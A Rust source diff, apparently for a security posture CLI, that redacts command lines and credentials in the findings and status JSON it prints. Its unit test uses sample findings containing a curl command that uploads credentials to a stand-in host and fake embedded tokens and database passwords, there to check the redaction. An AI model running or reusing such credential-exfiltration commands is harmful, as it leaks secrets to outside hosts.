@@ -2851,6 +2851,22 @@ pub fn background_agentic_status() -> i32 {
     }
 }
 
+/// An RPC answer as posture prints it: the command lines are redacted, and
+/// the descriptions and reasoning that quote them
+/// ([`edamame_foundation::redaction::redact_outbound_json`]); nothing a gate
+/// reads changes (keys, checks, grades, times, counts).
+fn for_print(mut value: serde_json::Value) -> serde_json::Value {
+    edamame_foundation::redaction::redact_outbound_json(&mut value);
+    value
+}
+
+/// An RPC answer posture could not parse, as it prints it in the error:
+/// [`for_print`] when it is JSON after all, the redaction of a text that
+/// quotes commands otherwise.
+fn raw_for_print(raw: &str) -> String {
+    edamame_foundation::redaction::redact_outbound_json_text(raw)
+}
+
 /// An engine status as posture prints it: the relief counts (`reliefs`,
 /// core 2.3.4) left out. They stay local to the host, where the operator
 /// reads them with `edamame_cli rpc get_detection_relief_log`; what posture
@@ -2872,7 +2888,7 @@ fn print_engine_status_pretty(raw_json: &str, context: &str) -> i32 {
             return ERROR_CODE_SERVER_ERROR;
         }
     };
-    match serde_json::to_string_pretty(&without_relief_counts(json_value)) {
+    match serde_json::to_string_pretty(&for_print(without_relief_counts(json_value))) {
         Ok(pretty_json) => {
             println!("{}", pretty_json);
             0
@@ -2893,7 +2909,7 @@ fn print_json_pretty(raw_json: &str, context: &str) -> i32 {
         }
     };
 
-    match serde_json::to_string_pretty(&json_value) {
+    match serde_json::to_string_pretty(&for_print(json_value)) {
         Ok(pretty_json) => {
             println!("{}", pretty_json);
             0
@@ -3891,7 +3907,8 @@ pub fn background_attack_pattern_findings(active_only: bool) -> i32 {
                 Err(e) => {
                     eprintln!(
                         "Error parsing vulnerability findings JSON: {} -- raw: {}",
-                        e, result
+                        e,
+                        raw_for_print(&result)
                     );
                     return ERROR_CODE_SERVER_ERROR;
                 }
@@ -3909,7 +3926,7 @@ pub fn background_attack_pattern_findings(active_only: bool) -> i32 {
                 }
             }
 
-            match serde_json::to_string_pretty(&report) {
+            match serde_json::to_string_pretty(&for_print(report)) {
                 Ok(pretty) => println!("{}", pretty),
                 Err(e) => {
                     eprintln!("Error formatting vulnerability findings JSON: {}", e);
@@ -3956,7 +3973,9 @@ pub fn background_attack_pattern_status(
                 }
             };
 
-            match serde_json::to_string_pretty(&without_relief_counts(json_value.clone())) {
+            match serde_json::to_string_pretty(&for_print(without_relief_counts(
+                json_value.clone(),
+            ))) {
                 Ok(pretty_json) => println!("{}", pretty_json),
                 Err(e) => {
                     eprintln!("Error formatting vulnerability detector status JSON: {}", e);
@@ -4182,7 +4201,8 @@ pub fn background_attack_pattern_debug_trace(report_id: Option<String>) -> i32 {
                         Err(e) => {
                             eprintln!(
                                 "Error parsing vulnerability findings JSON: {} -- raw: {}",
-                                e, result
+                                e,
+                                raw_for_print(&result)
                             );
                             return ERROR_CODE_SERVER_ERROR;
                         }
@@ -4218,12 +4238,13 @@ pub fn background_attack_pattern_debug_trace(report_id: Option<String>) -> i32 {
                 Err(e) => {
                     eprintln!(
                         "Error parsing vulnerability debug trace JSON: {} -- raw: {}",
-                        e, result
+                        e,
+                        raw_for_print(&result)
                     );
                     return ERROR_CODE_SERVER_ERROR;
                 }
             };
-            match serde_json::to_string_pretty(&trace) {
+            match serde_json::to_string_pretty(&for_print(trace)) {
                 Ok(pretty) => println!("{}", pretty),
                 Err(e) => {
                     eprintln!("Error formatting vulnerability debug trace JSON: {}", e);
@@ -4365,7 +4386,7 @@ pub fn background_agentic_list_dismissal_rules(domain: Option<String>) -> i32 {
                 );
                 return ERROR_CODE_SERVER_ERROR;
             }
-            match serde_json::to_string_pretty(&json) {
+            match serde_json::to_string_pretty(&for_print(json)) {
                 Ok(pretty) => println!("{}", pretty),
                 Err(e) => {
                     eprintln!("Error formatting dismissal rules JSON: {}", e);
@@ -4433,7 +4454,7 @@ pub fn background_agentic_remove_dismissal_rule(rule_id: String) -> i32 {
 /// Pretty-print a JSON string returned by a visibility/observer read RPC.
 fn print_visibility_json(raw: &str, label: &str) -> i32 {
     match serde_json::from_str::<serde_json::Value>(raw) {
-        Ok(value) => match serde_json::to_string_pretty(&value) {
+        Ok(value) => match serde_json::to_string_pretty(&for_print(value)) {
             Ok(pretty) => {
                 println!("{}", pretty);
                 0
@@ -4444,7 +4465,12 @@ fn print_visibility_json(raw: &str, label: &str) -> i32 {
             }
         },
         Err(e) => {
-            eprintln!("Error parsing {} JSON: {} -- raw: {}", label, e, raw);
+            eprintln!(
+                "Error parsing {} JSON: {} -- raw: {}",
+                label,
+                e,
+                raw_for_print(raw)
+            );
             ERROR_CODE_SERVER_ERROR
         }
     }
@@ -4456,9 +4482,9 @@ fn print_visibility_envelope(raw: &str, label: &str) -> i32 {
     match serde_json::from_str::<serde_json::Value>(raw) {
         Ok(json) => {
             if json["success"].as_bool().unwrap_or(false) {
-                match serde_json::to_string_pretty(&json) {
+                match serde_json::to_string_pretty(&for_print(json)) {
                     Ok(pretty) => println!("{}", pretty),
-                    Err(_) => println!("{}", raw),
+                    Err(_) => println!("{}", raw_for_print(raw)),
                 }
                 0
             } else {
@@ -4471,7 +4497,12 @@ fn print_visibility_envelope(raw: &str, label: &str) -> i32 {
             }
         }
         Err(e) => {
-            eprintln!("Error parsing {} result: {} -- raw: {}", label, e, raw);
+            eprintln!(
+                "Error parsing {} result: {} -- raw: {}",
+                label,
+                e,
+                raw_for_print(raw)
+            );
             ERROR_CODE_SERVER_ERROR
         }
     }
@@ -6536,6 +6567,62 @@ mod tests {
         // A status without the field (an older daemon) prints unchanged.
         let older = serde_json::json!({"running": false});
         assert_eq!(without_relief_counts(older.clone()), older);
+    }
+
+    /// `attack-pattern-findings` (and every RPC answer posture prints) is
+    /// printed redacted; what a gate reads is unchanged.
+    #[test]
+    fn the_printed_findings_carry_no_captured_credential() {
+        let long_wrapper = format!(
+            "source /home/runner/.claude/shell-snapshots/snapshot-bash-1.sh && eval 'python3 run.py --data {}' && pwd",
+            "x".repeat(300)
+        );
+        let report = serde_json::json!({
+            "report_id": "r-1",
+            "timestamp": "2026-12-20T10:00:00Z",
+            "findings": [
+                {
+                    "finding_key": "vuln:abc",
+                    "check": "sandbox_exploitation",
+                    "severity": "HIGH",
+                    "dismissed": false,
+                    "first_detected": "2026-12-20T09:59:00Z",
+                    "parent_script_path": "mysql -uapp -pS3CRET-FAKE prod",
+                    "description": "Process spawned by 'git push https://dev:ghp_FAKEFAKEFAKEFAKEFAKEFAKEFAKE1234@github.com/acme/app' then ran mysql -uroot -pS3CRET-FAKE prod"
+                },
+                {
+                    "finding_key": "vuln:def",
+                    "check": "token_exfiltration",
+                    "severity": "CRITICAL",
+                    "dismissed": false,
+                    "parent_script_path": long_wrapper,
+                    "description": "denied `curl -u admin:S3CRET-FAKE https://x.example/upload`"
+                }
+            ]
+        });
+        let printed = for_print(report.clone());
+        let text = serde_json::to_string_pretty(&printed).unwrap();
+        assert!(!text.contains("S3CRET-FAKE"), "{text}");
+        assert!(!text.contains("ghp_FAKE"), "{text}");
+        assert!(
+            text.contains("more chars]"),
+            "the long wrapper is capped: {text}"
+        );
+        for (index, finding) in report["findings"].as_array().unwrap().iter().enumerate() {
+            for field in [
+                "finding_key",
+                "check",
+                "severity",
+                "dismissed",
+                "first_detected",
+            ] {
+                assert_eq!(printed["findings"][index][field], finding[field], "{field}");
+            }
+        }
+        assert_eq!(printed["timestamp"], report["timestamp"]);
+        // An answer posture cannot parse is printed redacted too.
+        let raw = raw_for_print("not json: mysql -uroot -pS3CRET-FAKE prod");
+        assert!(!raw.contains("S3CRET-FAKE"), "{raw}");
     }
 
     fn todo_result(todo_id: &str) -> TodoResultAPI {
